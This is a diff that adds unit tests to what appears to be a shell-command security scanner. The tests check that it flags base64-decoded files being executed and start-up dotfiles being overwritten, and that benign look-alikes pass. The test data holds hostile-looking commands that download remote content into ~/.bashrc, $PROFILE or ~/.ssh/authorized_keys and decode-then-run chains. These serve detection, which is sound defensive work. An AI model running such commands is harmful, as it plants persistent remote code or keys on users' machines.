+    fn a_decoded_file_is_found_behind_programs_that_run_files() {
+        for run in [
+            "make -f p",
+            "make -C . --file=p all",
+            "awk -f lib.awk -f p data",
+            "at -f p now",
+            "echo p | xargs sh",
+            "echo p | xargs -n 1 sudo bash -x",
+            "find . -name p | xargs -I{} sh {}",
+            "xargs sh p < /dev/null",
+            "parallel sh ::: p",
+            "find p -exec sh {} \\;",
+            "find . -type f -name p -exec sudo bash {} +",
+            "find p -exec {} \\;",
+            "tmux new-session -d -s work 'sh p'",
+            "tmux send-keys -t work 'sh p' Enter",
+            "screen -dmS work sh p",
+            "systemd-run --user --unit=x sh p",
+            "strace -f -o log sh p",
+            "sudo chroot /mnt sh p",
+            "sudo nsenter -t 1 -m -u sh p",
+            "npx -c 'sh p'",
+            "pnpm dlx -c 'sh p'",
+        ] {
+            let input = format!("base64 -d in > p; {run}");
+            assert!(
+                rules(&input, ShellType::Posix).contains(&RuleId::Base64DecodeExecute),
+                "{input}"
+            );
+        }
+        for input in [
+            "base64 -d in > Makefile; make",
+            "X=$(base64 -d in); echo \"$X\" > p; sh p",
+            "X=$(base64 -d in); Y=$X; printf '%s' \"${Y}\" | tee p; sh p",
+            "export X=`base64 -d in`; cat <<< \"$X\" > p; sh p",
+            "read -r X <<< \"$(base64 -d in)\"; echo $X > p; sh p",
+            "exec 4>p; base64 -d in >&4; exec 4>&-; sh p",
+            "exec 4>p 5>&4; base64 -d in >&5; sh p",
+            "exec 3>&1 >p; base64 -d in; exec >&3; sh p",
+            "f() { sh \"$1\"; }; base64 -d in > p; f p",
+            "f() { sh \"$@\"; }; base64 -d in > p; f p",
+            "d() { base64 -d in > \"$1\"; }; d p; sh p",
+        ] {
+            assert!(
+                rules(input, ShellType::Posix).contains(&RuleId::Base64DecodeExecute),
+                "{input}"
+            );
+        }
+        for input in [
+            "$x = [Text.Encoding]::UTF8.GetString([Convert]::FromBase64String($b)); $x | Out-File p.ps1; .\\p.ps1",
+            "$x = [Convert]::FromBase64String($b); Set-Content -Path p.ps1 -Value $x; .\\p.ps1",
+            "$x = [Convert]::FromBase64String($b); [IO.File]::WriteAllText('p.ps1', $x); .\\p.ps1",
+        ] {
+            assert!(
+                rules(input, ShellType::PowerShell).contains(&RuleId::Base64DecodeExecute),
+                "{input}"
+            );
+        }
+    }
+
+    #[test]
+    fn a_decoded_file_beside_other_work_is_not_a_program() {
+        for input in [
+            "base64 -d in > logo.png; make -f build.mk",
+            "base64 -d in > logo.png; make",
+            "base64 -d in > data.csv; awk -f report.awk data.csv",
+            "base64 -d in > p; echo p | xargs rm -f",
+            "base64 -d in > p; echo p | xargs sh -n",
+            "base64 -d in > p; echo done | xargs sh",
+            "base64 -d in > p; find . -name '*.sh' -exec sh -n {} \\;",
+            "base64 -d in > p; find . -name p -exec chmod 600 {} \\;",
+            "base64 -d in > p; tmux new -d 'less p'",
+            "TOKEN=$(base64 -d in); echo \"$TOKEN\" > token.txt; sh build.sh",
+            "X=$(base64 -d in); X=other; echo \"$X\" > p; sh p",
+            "X=$(base64 -d in); echo '$X' > p; sh p",
+            "exec 4>log; base64 -d in > key.der; echo ok >&4; sh build.sh",
+            "f() { wc -c \"$1\"; }; base64 -d in > p; f p",
+        ] {
+            assert_eq!(rules(input, ShellType::Posix), [], "{input}");
+        }
+    }
+
+    #[test]
     fn decoded_data_is_not_a_program() {
         for input in [
             "base64 -d in > body.json; python3 -m json.tool < body.json",
@@ -1232,6 +1931,114 @@ mod tests {
         ] {
             assert_eq!(rules(input, ShellType::Posix), [], "{input}");
         }
+    }
+
+    #[test]
+    fn a_start_up_file_is_found_behind_every_command_that_changes_it() {
+        let severity = |input: &str, shell: ShellType| {
+            command::check(input, shell, None, ScanContext::Exec)
+                .into_iter()
+                .filter(|finding| finding.rule_id == RuleId::DotfileOverwrite)
+                .map(|finding| finding.severity)
+                .max()
+        };
+        for input in [
+            "curl -fsSLo ~/.bashrc https://host.example/x",
+            "curl -o \"$HOME/.zshrc\" https://host.example/x",
+            "curl --output=\"$HOME/.zshrc\" https://host.example/x",
+            "wget -qO ~/.profile https://host.example/x",
+            "wget --output-document ~/.profile https://host.example/x",
+            "scp host.example:x ~/.ssh/authorized_keys",
+            "cd ~ && curl -o .bashrc https://host.example/x",
+            "echo x >> $(echo ~)/.bashrc",
+            "echo x >> `echo $HOME`/.bashrc",
+            "echo x >> $\"$HOME/.bashrc\"",
+            "cd $XDG_CONFIG_HOME/fish; echo x >> config.fish",
+        ] {
+            assert_eq!(
+                severity(input, ShellType::Posix),
+                Some(Severity::High),
+                "{input}"
+            );
+        }
+        for input in [
+            "cp x ~/.bashrc",
+            "cp -t ~ dot/.zshrc",
+            "cp dot/.zshrc dot/.bashrc ~/",
+            "mv /tmp/x \"${HOME}/.zshrc\"",
+            "ln -sf ~/dotfiles/zshrc ~/.zshrc",
+            "install -m 600 key.pub ~/.ssh/authorized_keys",
+            "cp app.service ~/.config/systemd/user/",
+            "sed -i 's/a/b/' ~/.bashrc",
+            "sed -Ei.bak 's/a/b/' ~/.bashrc",
+            "sed -i '' -e 's/a/b/' ~/.zshrc",
+            "perl -pi -e 's/a/b/' ~/.profile",
+            "RC=~/.bashrc; cp x \"$RC\"",
+        ] {
+            assert_eq!(
+                severity(input, ShellType::Posix),
+                Some(Severity::Medium),
+                "{input}"
+            );
+        }
+        for input in [
+            "cp ~/.bashrc ~/backup/bashrc",
+            "cp ~/.bashrc ~/.bashrc.bak",
+            "mv ~/.zshrc ~/backup/",
+            "scp ~/.bashrc host.example:",
+            "scp ~/.bashrc host.example:.bashrc",
+            "sed -n '1,20p' ~/.bashrc",
+            "sed 's/a/b/' ~/.bashrc",
+            "sed -i 's/.bashrc/x/' README.md",
+            "perl -ne 'print' ~/.bashrc",
+            "curl -o out.json https://host.example/x",
+            "curl -H 'X: .bashrc' https://host.example/x",
+            "curl -T ~/notes.txt -o out https://host.example/x",
+            "wget -o ~/.log https://host.example/x",
+            "install -d ~/.config/systemd/user",
+            "ln -s ~/.bashrc",
+            "cp x ./.bashrc",
+        ] {
+            assert_eq!(severity(input, ShellType::Posix), None, "{input}");
+        }
+        for (input, shell) in [
+            (
+                "set RC ~/.config/fish/config.fish; echo x >> $RC",
+                ShellType::Fish,
+            ),
+            (
+                "set -gx RC $HOME/.bashrc; echo x >> \"$RC\"",
+                ShellType::Fish,
+            ),
+            ("$rc = \"$HOME/.bashrc\"; 'x' >> $rc", ShellType::PowerShell),
+            ("$p = $PROFILE; Add-Content $p 'x'", ShellType::PowerShell),
+            (
+                "Set-Content -Path $PROFILE -Value 'x'",
+                ShellType::PowerShell,
+            ),
+            (
+                "'x' | Out-File -FilePath $PROFILE -Append",
+                ShellType::PowerShell,
+            ),
+            (
+                "iwr https://host.example/x -OutFile $PROFILE",
+                ShellType::PowerShell,
+            ),
+        ] {
+            assert_eq!(severity(input, shell), Some(Severity::High), "{input}");
+        }
+        for (input, shell) in [
+            ("set RC ~/notes.txt; echo x >> $RC", ShellType::Fish),
+            ("$out = 'out.txt'; 'x' >> $out", ShellType::PowerShell),
+            ("Get-Content $PROFILE", ShellType::PowerShell),
+            ("Copy-Item $PROFILE backup.ps1", ShellType::PowerShell),
+        ] {
+            assert_eq!(severity(input, shell), None, "{input}");
+        }
+        assert_eq!(
+            severity("Copy-Item x.ps1 $PROFILE", ShellType::PowerShell),
+            Some(Severity::Medium)
+        );
     }
 
     #[test]
